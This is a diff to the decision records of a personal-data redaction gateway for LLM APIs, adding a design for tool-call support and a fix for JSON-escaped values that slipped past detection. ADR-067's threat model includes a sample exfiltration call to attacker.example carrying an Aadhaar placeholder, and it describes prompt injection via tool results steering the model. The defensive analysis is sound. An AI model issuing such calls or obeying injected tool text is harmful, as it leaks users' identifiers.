@@ -60,7 +60,7 @@ sections, since those two entries are half of this file.
 | [ADR-010](#adr-010) | Context policy — validated always, unvalidated only with a keyword                                                | 2026-09-28               | accepted¹ | in place 2026-09-28 (fail closed); ADR-026; ADR-028; ADR-030; ADR-031                                                                                                                                                                         |
 | [ADR-011](#adr-011) | Safety net — long numbers nobody claimed are redacted as NUMBER                                                   | 2026-09-28               | accepted¹ | ADR-022 (item 7); ADR-026; ADR-029                                                                                                                                                                                                            |
 | [ADR-012](#adr-012) | The per-request mapping is not encrypted in memory                                                                | —²                       | accepted¹ | —                                                                                                                                                                                                                                             |
-| [ADR-013](#adr-013) | Redaction module design — placeholders, the per-request mapping, and value keys                                   | 2026-09-28               | accepted¹ | correction in place 2026-10-03 (bug-log 58); ADR-030; ADR-031; ADR-037                                                                                                                                                                        |
+| [ADR-013](#adr-013) | Redaction module design — placeholders, the per-request mapping, and value keys                                   | 2026-09-28               | accepted¹ | corrections in place 2026-10-03 (bug-log 58) and 2026-12-26 (bug-log 90); ADR-030; ADR-031; ADR-037                                                                                                                                           |
 | [ADR-014](#adr-014) | The request and response allowlist                                                                                | —²                       | accepted¹ | ADR-019 (2026-09-29, streaming accepted; noted in place); ADR-030                                                                                                                                                                             |
 | [ADR-015](#adr-015) | Request body limit — 256 KiB                                                                                      | 2026-09-29               | accepted¹ | —                                                                                                                                                                                                                                             |
 | [ADR-016](#adr-016) | Production hardening — no dumps, no inspector, and Node ≥ 22.20                                                   | 2026-09-29               | accepted¹ | ADR-047 (2026-10-10; noted in place)                                                                                                                                                                                                          |
@@ -203,6 +203,8 @@ ADR-041's sections (numbered in the entry; ▸ marks a subsection):
 | [ADR-064](#adr-064) | A 95% interval beside every held-out figure                                                          | 2026-12-24 | accepted (the user's decision)                                        | —                                                                                                                                                                                                       |
 | [ADR-065](#adr-065) | Code scanning with CodeQL, GitHub's default setup                                                    | 2026-12-24 | accepted (the user's decision)                                        | —                                                                                                                                                                                                       |
 | [ADR-066](#adr-066) | An optional rate limit per client address, off by default                                            | 2026-12-25 | accepted (the user's decision)                                        | —                                                                                                                                                                                                       |
+| [ADR-067](#adr-067) | Tool calls: placeholders by default, real values only for listed arguments                           | 2026-12-26 | proposed (design only)                                                | —                                                                                                                                                                                                       |
+| [ADR-068](#adr-068) | A text with JSON escapes is read twice: as written, and decoded                                      | 2026-12-26 | accepted (bug fix the user asked for)                                 | —                                                                                                                                                                                                       |
 
 ¹ No status of its own. The preamble above says each entry records an
 accepted decision, and nothing in the entry says otherwise; where part of
@@ -1233,13 +1235,14 @@ value)` returns the existing placeholder for `key` or assigns the next free
 **Value keys** (what `getOrAssign` deduplicates on, so the same real-world
 value gets one placeholder however it is written):
 
-| Type                  | Key                                                                                                                                                      |
-| --------------------- | -------------------------------------------------------------------------------------------------------------------------------------------------------- |
-| Aadhaar, Card, Number | digits only (`normalise(surface).text` with everything but `0-9` stripped)                                                                               |
-| PAN                   | `normalise(surface).text.toUpperCase()`                                                                                                                  |
-| Email                 | `normalise(surface).text.toLowerCase()`                                                                                                                  |
-| Phone                 | `parsePhoneNumberFromString(normalise(surface).text, { defaultCountry: 'IN' })`'s E.164 form, or the normalised surface text if that returns `undefined` |
-| Literal               | the exact matched text (case-sensitive), so `[PAN_1]` and `[pan_1]` are two different literals, each restored byte-for-byte                              |
+| Type          | Key                                                                                                                                                      |
+| ------------- | -------------------------------------------------------------------------------------------------------------------------------------------------------- |
+| Aadhaar, Card | digits only (`normalise(surface).text` with everything but `0-9` stripped)                                                                               |
+| Number        | `normalise(surface).text` without hyphens and dashes (digits only until 2026-12-26; bug-log 90)                                                          |
+| PAN           | `normalise(surface).text.toUpperCase()`                                                                                                                  |
+| Email         | `normalise(surface).text.toLowerCase()`                                                                                                                  |
+| Phone         | `parsePhoneNumberFromString(normalise(surface).text, { defaultCountry: 'IN' })`'s E.164 form, or the normalised surface text if that returns `undefined` |
+| Literal       | the exact matched text (case-sensitive), so `[PAN_1]` and `[pan_1]` are two different literals, each restored byte-for-byte                              |
 
 `surface` is always `detect()`'s span sliced from the **original** text (not
 normalised), matching how a value is sent if left unredacted; it is
@@ -16948,3 +16951,255 @@ body is read, so a flood of wrong tokens is limited too. `/health` and
   the proxy instead, as before.
 - Tests: `test/unit/gateway/rate-limit.test.ts` on a fake clock, and
   `test/integration/rate-limit.test.ts` on the real server.
+
+---
+
+<a id="adr-067"></a>
+
+## ADR-067: Tool calls — placeholders by default, real values only for listed arguments (2026-12-26; proposed)
+
+**Status.** Proposed: a design only. Nothing is built, and tool calls are
+still refused (ADR-014). The recommendations are the assistant's; the
+five decisions at the end are the user's to make.
+
+**Context.** An application with tools sends the model a list of
+functions. The model can answer with a call, `find_orders` with
+`{"email":"[EMAIL_1]"}`; the application runs it and sends the result back
+as a `tool` message. Pseudonym refuses all of this with a 400, so such an
+application cannot use it, and its database rows reach the provider as
+they are.
+
+Personal data sits in three places: **tool results** (the most: whole
+records), **call arguments** (placeholders on the way out, real values
+when the client resends the history), and **tool definitions** (example
+values in descriptions and schemas).
+
+Tool data is JSON, and redaction reads plain text. A probe on 2026-12-26
+passed JSON text through `redactMessage()` and `restore()`. The first two
+rows were leaks in ordinary messages too, and were fixed the same day
+([ADR-068](#adr-068)); the last two remain:
+
+| JSON text                                 | What happened                                                                   |
+| ----------------------------------------- | ------------------------------------------------------------------------------- |
+| `"user\u0040example.com"`                 | **Sent as written**: the escape hid the `@`. Fixed by ADR-068                   |
+| A phone in `\u`-escaped Devanagari digits | **Sent as written**. Python's `json.dumps` writes this. Fixed by ADR-068        |
+| `"Contact:\nuser@example.com"`            | Redacted, but held as `nuser@example.com`, so the wrong value would be restored |
+| Restoring a secret that contains a `"`    | Invalid JSON                                                                    |
+
+So "redact a tool result like any other message" is not enough.
+
+**The rule.** Everything sent to the provider is redacted, tool data
+included. The application receives placeholders in call arguments, unless
+the operator listed that argument of that tool.
+
+### 1. Reading JSON: one walker for results and arguments
+
+A result or `arguments` string that parses as JSON is walked. Each string,
+number and key is decoded, redacted on its own, and written back as valid
+JSON. A detected number becomes a string placeholder. The key is given to
+the detectors as context (`"aadhaar": "…"` is the keyword they need) but is
+never part of the value. What is sent is the rewritten JSON, so what was
+checked is what leaves. Numbers keep their source text, since
+`JSON.parse` rounds long ones. Text that is not JSON is redacted as a
+message is today.
+
+Tool data shares the request's one mapping, in conversation order, so an
+email is the same placeholder in the user's message and in the database
+row. The policy (ADR-057) applies unchanged: a blocked type in a tool
+result refuses the request.
+
+### 2. Restoring arguments
+
+The client's code _runs_ with an argument. Injected text in a tool result
+can ask for `http_get("https://attacker.example/?d=[AADHAAR_1]")`; restoring
+that would make the application send the number out itself.
+
+| Option                              | Result                                                                         |
+| ----------------------------------- | ------------------------------------------------------------------------------ |
+| A. Restore every argument           | Works at once, and opens that path for every tool                              |
+| B. Never restore                    | Safe, but `find_orders` searches for the text `[EMAIL_1]`                      |
+| C. List tools                       | Useful, but `send_email` then gets real values in its body as well as its `to` |
+| **D. List arguments, tool by tool** | The operator says exactly where a real value may go. **Recommended**           |
+
+`PSEUDONYM_RESTORE_TOOL_ARGUMENTS=find_orders.email,send_email.to`, empty by
+default; a name covers everything nested under that top-level argument.
+Even there, nothing is restored inside a URL or before a host name
+(ADR-018), and `PSEUDONYM_RESTORE_IN_UNSAFE_REGIONS` does not apply to
+arguments. That check sees one string at a time: in the probe,
+`{"host":"attacker.example","q":"d=[EMAIL_1]"}` was restored. Listing single
+arguments limits this; it does not remove it.
+
+Arguments that are not valid JSON are passed on with their placeholders,
+for the client to handle.
+
+**A cost for unlisted tools.** The client resends its history with
+`[EMAIL_1]` still in the call. ADR-002 treats that as text the user typed,
+so the model sees `[LITERAL_1]`. Nothing leaks, but the model loses the link
+between the two, which may hurt later turns. To be measured.
+
+### 3. Tool definitions
+
+Descriptions are redacted, after the messages and `stop`, so they never
+renumber the history. A value detected anywhere else (a name, a key, an
+`enum`, a default, an example) is a 400 that says which tool, by position,
+and which type. A placeholder there would change what the tool means.
+
+### 4. Streaming
+
+A call's argument fragments can split anywhere, so each call is held until
+it is complete, restored, and sent as one chunk, within the existing
+stream size cap. Text still streams as it does now. If the stream fails, an
+unfinished call is dropped, never sent in part. Tests feed one restorer
+both ways, as for text.
+
+### 5. Ids and signatures
+
+Both are client-sent strings that detectors cannot judge, so neither is
+forwarded.
+
+- **Call ids** are replaced by position (`call_1`, `call_2`). A result whose
+  id matches no earlier call is a 400.
+- **Gemini 3 signatures.** Google answers 400 if a call comes back without
+  its `thought_signature` (ADR-041, section 15). OpenAI clients do not know
+  the field.
+
+| Option                                            | For and against                                                                                                     |
+| ------------------------------------------------- | ------------------------------------------------------------------------------------------------------------------- |
+| Forward what the client returns                   | An unredacted channel to the provider; fails if the client drops the field                                          |
+| Sign it with a gateway key, forward if it matches | Safe, but adds a secret to manage, and still depends on the client                                                  |
+| **Send Google's documented skip value**           | No state, no secret, nothing from the client. Google advises against it, so quality may drop. **Recommended first** |
+
+Google documents that value for its own API. Whether the OpenAI-compatible
+endpoint takes it is not known, so this is measured before anything else
+is built for Gemini.
+
+### 6. What is accepted
+
+`tools` of type `function`, `tool_choice`, `parallel_tool_calls`, assistant
+`tool_calls`, and `tool` messages. Still refused: the older `functions` and
+`function_call`, custom and hosted tools, and non-text results. A call to a
+tool the request did not define is a 502. Ollama's documentation does not
+list `tool_choice` as supported (read 2026-12-26), so there anything but
+`auto` is refused here.
+
+### What this does not protect against
+
+- **Names and addresses in database rows.** Names are off by default and
+  postal addresses are not detected, so a customer record would still send
+  both. This is the largest gap, and it must be stated wherever tool
+  support is.
+- **Misuse of a listed argument.** Injected text can still make the model
+  email the wrong person. The list limits where values go, not what the
+  model decides.
+- **What the tool does.** Its own logs and network calls are outside
+  Pseudonym.
+
+### How it would be proven
+
+- The no-leak and canary tests, extended to results, arguments, definitions
+  and every new error, with each row of the probe table as a case. The last
+  two rows must fail against a build without the walker.
+- Property tests: any value survives redact, JSON and restore; arguments
+  split at random restore the same as whole.
+- An unlisted argument never holds a real value; nor does a URL in a listed
+  one.
+- A new evaluation set of synthetic tool results, reported on its own,
+  since rows of data are not the prose measured so far.
+- Recorded calls from both providers, and a mutation list for the argument
+  list and the walker.
+
+### Build order
+
+1. The walker and its tests, with nothing connected.
+2. Requests: schema, results, history, definitions, ids.
+3. Whole answers, with restoration by list, on Ollama.
+4. Streaming.
+5. The evaluation set, then Gemini.
+
+Tool calls stay refused until step 4 is done, so no half-built path can
+forward tool data. This would be the largest change since the gateway
+itself.
+
+**For the user to decide.**
+
+1. Build it, or keep it as a design? The project was called finished on
+   2026-12-24.
+2. Restoration: option D, by argument?
+3. Definitions: redact descriptions and refuse values elsewhere?
+4. Gemini: the skip value first, or Ollama only to begin with?
+5. Is it acceptable to ship with names and addresses in rows uncovered, if
+   that is stated plainly?
+
+---
+
+<a id="adr-068"></a>
+
+## ADR-068: A text with JSON escapes is read twice, as written and decoded (2026-12-26; bug-log 89)
+
+**Context.** People paste JSON into a chat: logs, API answers, database
+rows. JSON writes a line break as a backslash and an "n", and may write any
+character as `\u` and four hex digits. The detectors read those as
+ordinary letters and digits, so a PAN after a line break looked glued to
+an "n", and an `@` written `\u0040` was not there to find. Found on
+2026-12-26 while designing tool calls (ADR-067); it affected ordinary
+messages. In the no-leak test's histories written as JSON, 237 of 899
+planted values were sent; with this change, none.
+
+**Options.**
+
+| Option                                                          | For and against                                                                                                                        |
+| --------------------------------------------------------------- | -------------------------------------------------------------------------------------------------------------------------------------- |
+| Decode in `normalise()`                                         | One reading, but a Windows path (`C:\new`) or a password with a backslash would be read wrongly, which can lose a detection made today |
+| Parse the message as JSON                                       | Exact, but pasted JSON is usually part of a message, cut short, or inside another string                                               |
+| Refuse messages with escapes                                    | Safe, but refuses ordinary code and logs                                                                                               |
+| **Read the text a second time, decoded, and add what it finds** | Never costs a detection, since the first reading is unchanged. Such a text takes about twice as long. **Chosen**                       |
+
+**Decision.** `detect()` reads a text that has an escape once as written
+and once decoded (`src/detection/escapes.ts`). Spans of the second reading
+are mapped back to whole escapes in the original, and the two sets go
+through the usual overlap rules together.
+
+- **Any run of backslashes is read as one**, because JSON inside a JSON
+  string doubles them.
+- **The leftover letter.** Read as written, the safety net takes the "n" of
+  a line break together with the number after it. When the decoded number
+  wins, a detection of that letter alone is left, and is dropped. Only a
+  `NUMBER` is dropped, and only the letter of a short escape: the first
+  versions of this rule dropped more, and the fuzz found digits and an
+  email's first letter that were then sent.
+- **Value keys are decoded too**, so an escaped email shares its plain
+  form's placeholder and matches an allowed value (ADR-057). Not for
+  secrets, where a backslash may be part of the password.
+
+**Evidence** (ADR-039's before and after fuzz, 100,000 texts per run). The
+fuzz gained `--escapes on`, which writes parts of its texts as escapes.
+
+| Run                         | Redacted before, sent now | Texts with something sent before, redacted now |
+| --------------------------- | ------------------------- | ---------------------------------------------- |
+| Escapes on, names off (39)  | 0                         | 28,414                                         |
+| Escapes on, names on (40)   | 0                         | 27,423                                         |
+| Escapes off, names off (39) | 0                         | 0 (no text differs)                            |
+| Escapes off, names on (40)  | 0                         | 0 (no text differs)                            |
+
+With before and after swapped, 20,000 texts, the check fails, as it must.
+
+**Consequences.**
+
+- A text with no escape is read once, as before. One with escapes took
+  about twice as long: 41 to 45 ms before and 88 to 94 ms after for 48,704
+  characters of JSON (medians, three runs each, Node 26.15.1).
+- `C:\new` is read as a line break by the second reading. That can only
+  add a detection, for example a number right after `\n` in a path.
+- **Still wrong, but not sent:** `\nuser@example.com` is held as
+  `nuser@example.com`. The two cannot be told apart, and dropping the "n"
+  could send part of an address. The answer restores correctly in place;
+  the value alone would show the extra letter.
+- **Still not covered:** a person's name written with escapes (names are
+  found in the text as written), and other encodings: `%40`, `&#64;`, `\x40`
+  and base64.
+- Redacted text can be invalid JSON, since `\[EMAIL_1]` is not an escape.
+  A message is text, so nothing parses it; tool data would need ADR-067's
+  walker.
+- Tests: `test/unit/detection/escapes.test.ts`, a timing test beside it,
+  a pasted-JSON run in `test/integration/no-leak.test.ts`, and
+  `scripts/mutations/escapes.ts` (10 of 10 caught).
